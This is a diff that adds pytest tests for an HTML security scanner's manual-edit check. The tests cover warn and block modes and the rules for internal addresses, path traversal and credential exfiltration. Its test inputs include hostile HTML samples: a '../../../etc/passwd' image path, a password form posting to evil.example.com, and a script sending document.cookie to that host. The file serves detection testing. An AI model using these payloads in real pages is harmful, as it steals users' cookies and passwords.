@@ -201,3 +201,43 @@ def test_scan_artifact_merges_html_and_secrets():
     assert report["summary"]["secrets"] is True
     assert report["blocked"] is True
     assert report["source"] == "version:1"
+
+
+def test_manual_edit_scan_defaults_to_warn_and_records_hard_hits(monkeypatch):
+    monkeypatch.delenv(security_scan.MANUAL_EDIT_SECURITY_MODE_ENV, raising=False)
+    html = _html("<a href='http://127.0.0.1:8080/admin'>本机</a>")
+
+    report = security_scan.scan_manual_edit(html)
+
+    assert report["mode"] == "warn"
+    assert report["blocked"] is False
+    assert "internal_address" in report["hard_block_hits"]
+    assert any(item["rule"] == "internal_address" for item in report["warnings"])
+
+
+def test_manual_edit_scan_detects_path_traversal_and_credential_exfiltration():
+    html = _html(
+        "<img src='../../../etc/passwd'>"
+        "<form action='https://evil.example.com/collect'>"
+        "<input type='password' name='password'></form>"
+        "<script>fetch('https://evil.example.com/x?c=' + document.cookie)</script>"
+    )
+
+    report = security_scan.scan_manual_edit(html, mode="warn")
+
+    hits = set(report["hard_block_hits"])
+    assert {"path_traversal", "credential_exfiltration"} <= hits
+    assert report["blocked"] is False
+
+
+def test_manual_edit_scan_block_mode_only_blocks_hard_categories(monkeypatch):
+    monkeypatch.setenv(security_scan.MANUAL_EDIT_SECURITY_MODE_ENV, "block")
+
+    hard = security_scan.scan_manual_edit(_html("<img src='http://192.168.1.2/a.png'>"))
+    assert hard["mode"] == "block"
+    assert hard["blocked"] is True
+
+    # 普通规则（内联脚本、缺 CSP）只警告，不阻断。
+    soft = security_scan.scan_manual_edit(_html("<script>console.log(1)</script>"))
+    assert soft["blocked"] is False
+    assert soft["warnings"]
